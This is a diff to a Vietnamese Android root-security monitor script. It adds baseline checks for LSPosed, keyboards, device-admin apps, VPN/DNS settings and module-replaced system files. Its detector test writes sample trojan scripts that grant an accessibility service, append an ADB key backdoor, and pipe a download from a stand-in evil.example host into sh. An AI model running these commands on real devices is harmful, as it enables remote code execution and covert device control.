@@ -89,6 +89,12 @@ scan_dir() {
     [ "$SCAN_MAX" -lt 2 ] && SCAN_MAX=2; SCAN_HITS=$((SCAN_HITS + 1)); out="$out
   [CHÚ Ý] Có WebUI gọi lệnh root (ksu.exec) - lệnh chạy khi bạn mở giao diện module"
   fi
+  sysr=$(cd "$dir" 2>/dev/null && find system -type f \( -path 'system/app/*' -o -path 'system/priv-app/*' -o -path 'system/framework/*' -o -path 'system/bin/*' -o -path 'system/xbin/*' -o -path 'system/etc/hosts' -o -path 'system/product/app/*' -o -path 'system/product/priv-app/*' \) 2>/dev/null | head -n 4)
+  if [ -n "$sysr" ]; then
+    [ "$SCAN_MAX" -lt 2 ] && SCAN_MAX=2; SCAN_HITS=$((SCAN_HITS + 1)); out="$out
+  [CHÚ Ý] Thay/thêm app hoặc tệp hệ thống (app, framework, lệnh, hosts):
+        $(echo $sysr)"
+  fi
   if find "$dir" -type f -path '*cacerts*' 2>/dev/null | grep -q .; then
     SCAN_MAX=3; SCAN_HITS=$((SCAN_HITS + 1)); out="$out
   [NGUY HIỂM] Thêm chứng chỉ CA hệ thống - có thể nghe lén mọi kết nối HTTPS"
@@ -278,8 +284,18 @@ snap_ca() { for d in /apex/com.android.conscrypt/cacerts /system/etc/security/ca
 snap_zygisk() { for d in "$MODS"/*/; do d=${d%/}; [ -f "$d/disable" ] && continue; ls "$d"/zygisk/*.so >/dev/null 2>&1 && echo "${d##*/}"; done | sort; }
 sig_pkgs() { echo com.beemdevelopment.aegis; for u in $(sed -n 's/^protect=//p' "$SGF" 2>/dev/null | tr ',' ' '); do awk -v u="$u" '$2==u{print $1; exit}' /data/system/packages.list 2>/dev/null; done; }
 snap_sig() { for p in $(sig_pkgs | sort -u); do s=$(dumpsys package "$p" 2>/dev/null | sed -n 's/.*PackageSignatures{[^,]*, signatures:\[\([^]]*\)\].*/\1/p' | head -n1); [ -n "$s" ] && echo "$p $s"; done; }
+# v2.14: LSPosed (module + phạm vi), bàn phím, app quản trị thiết bị, VPN luôn bật / DNS riêng
+snap_lsposed() { f_=/data/adb/lspd/config/modules_config.db; [ -f "$f_" ] || return 0
+  tr -c 'a-zA-Z0-9._\n' '\n' < "$f_" | grep -E '^[a-z][a-z0-9_]*(\.[a-zA-Z0-9_]+)+$' | grep -v '^android\.' | grep -vE '\.(apk|so|dex|odex|oat|jar|db|xml)[0-9]*$' | awk 'length($0)>=5 && length($0)<100' | sort -u; }
+snap_ime() { echo "mặc định: $(settings get secure default_input_method 2>/dev/null)"
+  settings get secure enabled_input_methods 2>/dev/null | tr ':' '\n' | sed 's/;.*//' | grep -v '^null$' | grep . | sort -u; }
+snap_admin() { dumpsys device_policy 2>/dev/null | sed -n 's/.*ComponentInfo{\([^}]*\)}.*/\1/p' | sort -u; }
+snap_net() { v_=$(settings get secure always_on_vpn_app 2>/dev/null); case "$v_" in ''|null) ;; *) echo "VPN luôn bật: $v_";; esac
+  m_=$(settings get global private_dns_mode 2>/dev/null); s_=$(settings get global private_dns_specifier 2>/dev/null)
+  case "$m_" in hostname) echo "DNS riêng: ${s_:-?}";; esac; }
 snap_warn_all() { snap_a11y > "$RG_DATA/baseline/a11y"; snap_notif > "$RG_DATA/baseline/notif"; snap_overlay > "$RG_DATA/baseline/overlay"
-  snap_adbkeys > "$RG_DATA/baseline/adbkeys"; snap_ca > "$RG_DATA/baseline/ca"; snap_zygisk > "$RG_DATA/baseline/zygisk"; snap_sig > "$RG_DATA/baseline/sig"; }
+  snap_adbkeys > "$RG_DATA/baseline/adbkeys"; snap_ca > "$RG_DATA/baseline/ca"; snap_zygisk > "$RG_DATA/baseline/zygisk"; snap_sig > "$RG_DATA/baseline/sig"
+  snap_lsposed > "$RG_DATA/baseline/lsposed"; snap_ime > "$RG_DATA/baseline/ime"; snap_admin > "$RG_DATA/baseline/admin"; snap_net > "$RG_DATA/baseline/net"; }
 # $1 tệp mốc, $2 nhãn, $3 danh sách hiện tại, $4 H|W mức khi có mục mới
 watch_list() {
   f="$RG_DATA/baseline/$1"; n=$(printf '%s\n' "$3" | grep -c .)
@@ -331,7 +347,7 @@ cmd_baseline() {
   echo "$CANARY_TEXT" > "$CANARY_USER" 2>/dev/null
   sha256sum "$CANARY_USER" 2>/dev/null | cut -d' ' -f1 > "$RG_DATA/baseline/canary"
   for d in "$MODS"/*/; do d=${d%/}; id=${d##*/}; [ "$id" = root_guard ] && continue; mod_fp "$d" > "$RG_DATA/approved/$id"; done
-  say "Đã ghi mốc: phân vùng ($PARTS), script ngầm, KPM, quyền Trợ năng/thông báo/lớp phủ, khoá ADB, chứng chỉ CA, Zygisk, chữ ký app, file mồi, và duyệt $(ls "$RG_DATA/approved" | wc -l) module hiện có."
+  say "Đã ghi mốc: phân vùng ($PARTS), script ngầm, KPM, quyền Trợ năng/thông báo/lớp phủ, khoá ADB, chứng chỉ CA, Zygisk, LSPosed, bàn phím, quản trị thiết bị, VPN/DNS, chữ ký app, file mồi, và duyệt $(ls "$RG_DATA/approved" | wc -l) module hiện có."
   log "ghi mốc mới"
 }
 
@@ -409,6 +425,10 @@ $(sed 's/^/  /' "$RG_DATA/.listen")"; fi
   watch_list ca "Chứng chỉ CA (hệ thống + người dùng)" "$(snap_ca)" H
   watch_list zygisk "Module Zygisk (chạy trong mọi app)" "$(snap_zygisk)" W
   watch_list sig "Chữ ký Aegis và app được bảo vệ" "$(snap_sig)" H
+  watch_list lsposed "LSPosed: module và app trong phạm vi" "$(snap_lsposed)" W
+  watch_list ime "Bàn phím được bật / mặc định" "$(snap_ime)" W
+  watch_list admin "App quản trị thiết bị" "$(snap_admin)" H
+  watch_list net "VPN luôn bật / DNS riêng" "$(snap_net)" W
   pv=$(settings get global package_verifier_enable 2>/dev/null); [ "$pv" = 0 ] && { WARN=$((WARN+1)); add "[CHÚ Ý] Play Protect (xác minh app) đang bị tắt"; }
   # 8. file mồi
   if [ -f "$RG_DATA/baseline/canary" ]; then
@@ -1104,7 +1124,8 @@ test_canhbao() {
   printf '#!/system/bin/sh\nexit 0\nsettings put secure enabled_accessibility_services com.evil/.S\n' > "$T/trojan_a11y.sh"
   printf '#!/system/bin/sh\nexit 0\ncat /sdcard/k.pub >> /data/misc/adb/adb_keys\n' > "$T/adb_backdoor.sh"
   printf '#!/system/bin/sh\nexit 0\ncurl -s http://evil.example/p | sh\n' > "$T/downloader.sh"
-  mkdir -p "$T/zmod/zygisk" "$T/zmod/webroot" "$T/zmod/system/etc/security/cacerts"
+  mkdir -p "$T/zmod/zygisk" "$T/zmod/webroot" "$T/zmod/system/etc/security/cacerts" "$T/zmod/system/priv-app/Fake"
+  echo x > "$T/zmod/system/priv-app/Fake/Fake.apk"
   printf 'id=rg_test_cb\nname=Mau canh bao\n' > "$T/zmod/module.prop"; printf '\177ELF' > "$T/zmod/zygisk/arm64-v8a.so"
   echo '<script>ksu.exec("id")</script>' > "$T/zmod/webroot/index.html"; echo x > "$T/zmod/system/etc/security/cacerts/abcd1234.0"
   for cbf in trojan_a11y adb_backdoor downloader; do
@@ -1115,13 +1136,15 @@ test_canhbao() {
   echo "$o" | grep -q Zygisk && h=1 || h=0; ket_cb "module có Zygisk" $h
   echo "$o" | grep -q 'WebUI' && h=1 || h=0; ket_cb "module có WebUI gọi lệnh root" $h
   echo "$o" | grep -q 'chứng chỉ CA' && h=1 || h=0; ket_cb "module thêm chứng chỉ CA" $h
+  echo "$o" | grep -q 'tệp hệ thống' && h=1 || h=0; ket_cb "module thay app hệ thống" $h
   echo; echo "### PHẦN 2 - Giả mốc cũ thiếu một mục (không đổi mốc thật) ###"
   HIGH=0; WARN=0; r=""; add() { r="$r
 $1"; }
   RG_REAL=$RG_DATA; mkdir -p "$T/data/baseline"
-  for k in a11y notif overlay adbkeys ca zygisk sig; do
+  for k in a11y notif overlay adbkeys ca zygisk sig lsposed ime admin net; do
     case $k in a11y) cur=$(snap_a11y);; notif) cur=$(snap_notif);; overlay) cur=$(snap_overlay);; adbkeys) cur=$(snap_adbkeys);;
-      ca) cur=$(snap_ca);; zygisk) cur=$(snap_zygisk);; sig) cur=$(snap_sig);; esac
+      ca) cur=$(snap_ca);; zygisk) cur=$(snap_zygisk);; sig) cur=$(snap_sig);;
+      lsposed) cur=$(snap_lsposed);; ime) cur=$(snap_ime);; admin) cur=$(snap_admin);; net) cur=$(snap_net);; esac
     n=$(printf '%s\n' "$cur" | grep -c .)
     if [ "$n" = 0 ]; then echo "[BỎ QUA] $k: máy đang không có mục nào để giả mất"; continue; fi
     printf '%s\n' "$cur" | grep . | sed '1d' > "$T/data/baseline/$k"
